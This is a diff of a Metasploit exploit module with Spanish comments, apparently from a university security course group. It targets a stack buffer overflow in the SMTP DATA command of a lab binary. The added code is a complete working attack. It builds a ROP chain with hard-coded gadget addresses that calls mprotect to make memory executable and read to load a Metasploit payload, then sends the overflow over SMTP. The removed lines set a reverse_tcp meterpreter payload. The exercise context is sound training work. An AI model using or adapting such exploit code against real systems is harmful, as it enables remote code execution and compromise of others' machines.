@@ -5,59 +5,73 @@ class MetasploitModule < Msf::Exploit::Remote
 
   def initialize(info = {})
     super(update_info(info,
-      'Name'           => 'SMTP Fake Binary Buffer Overflow',
+      'Name'           => 'Buffer overflow SMTP (smtp1.32.bin)',
       'Description'    => %q{
-        Desbordamiento de buffer en un binario que simula SMTP.
+        Desbordamiento de buffer en el comando DATA del servicio SMTP.
+        Usa una cadena ROP para ejecutar el payload de Metasploit.
       },
-      'Author'         => ['Tu Nombre'],
+      'Author'         => ['Grupo SSI09'],
       'License'        => MSF_LICENSE,
       'Platform'       => 'linux',
       'Arch'           => ARCH_X86,
-      'Targets'        => [
-        [ 'Linux x86 (execute_cmd)', { 'Ret' => 0x08049ca4 } ]
-      ],
       'Payload'        => {
-        'BadChars' => "\x00\x0a\x0d",
-        'Space'    => 2000,
+        'Space'    => 1024,  # lo que lee el read de la cadena ROP
+        'BadChars' => ''     # el payload va por read, no por el SMTP
       },
       'DefaultOptions' => {
-        'EXITFUNC'  => 'thread',
-        'PAYLOAD'   => 'linux/x86/meterpreter/reverse_tcp',
-        'LHOST'     => '127.0.0.1',
-        'LPORT'     => 4444,
+        # esto lo tuvimos que poner porque Meterpreter se moria al cerrar
+        # la conexion; con el fork el payload corre en un hijo y aguanta
+        'PrependFork' => true
       },
-      'DisclosureDate' => '2026-12-09',
-      'DefaultTarget'  => 0
+      'Targets'        => [
+        [ 'smtp1.32.bin (Linux x86)',
+          { 'Offset' => 396 } 
+        ]
+      ],
+      'DefaultTarget'  => 0,
+      'DisclosureDate' => '2026-12-10'
     ))
 
     register_options([
-      Opt::RPORT(4209),
-      OptAddress.new('RHOSTS', [true, 'The target host', '127.0.0.1']),
+      Opt::RPORT(4209)
     ])
   end
 
   def exploit
+    # direcciones sacadas con nm y ROPgadget
+    mprotect = 0x0807eca0
+    read     = 0x0807d730
+    pop3     = 0x0807fbfc
+    page     = 0x08110000
+    buf      = 0x08110800
+
+    # mprotect(page, 0x1000, 7): deja la pagina del BSS como RWX
+    rop  = [mprotect, pop3, page, 0x1000, 7].pack('V*')
+    # read(0, buf, 1024): lee el payload del socket y lo deja en buf
+    rop << [read, pop3, 0, buf, 1024].pack('V*')
+    # al volver read, saltamos a buf
+    rop << [buf].pack('V')
+
+    # la linea vulnerable se lee con scanf(%[^\n]), asi que un \n la corta
+    if rop.include?("\x0a")
+      fail_with(Failure::BadConfig, 'La cadena ROP tiene un 0x0a')
+    end
+
     connect
 
-    buf = payload.encoded
+    sock.put("MAIL FROM: a\n")
+    sock.put("RCPT TO: b\n")
+    sock.put("DATA\n")
 
-    buffer = "A" * 396
-    buffer << [target.ret].pack('V')
-    buffer << buf
+    sock.put("A" * target['Offset'] + rop + "\n")
+    sock.put(".\n")
 
-    print_status("Conectando a #{rhost}:#{rport}...")
-
-    sock.put("MAIL FROM: DIDDY\r\n")
-    sock.put("RCPT TO: KONG\r\n")
-    sock.put("DATA\r\n")
-
-    sock.put(buffer + "\r\n")
-
-    sock.put(".\r\n")
-
-    print_status("Payload enviado. Esperando sesión...")
+    # esperamos un poco y mandamos el payload aparte, para que no lo lea  el scanf y lo recoja el read de la cadena ROP
+    Rex.sleep(1)
+    sock.put(payload.encoded)
 
     handler
-    disconnect
+
+    Rex.sleep(8)
   end
 end
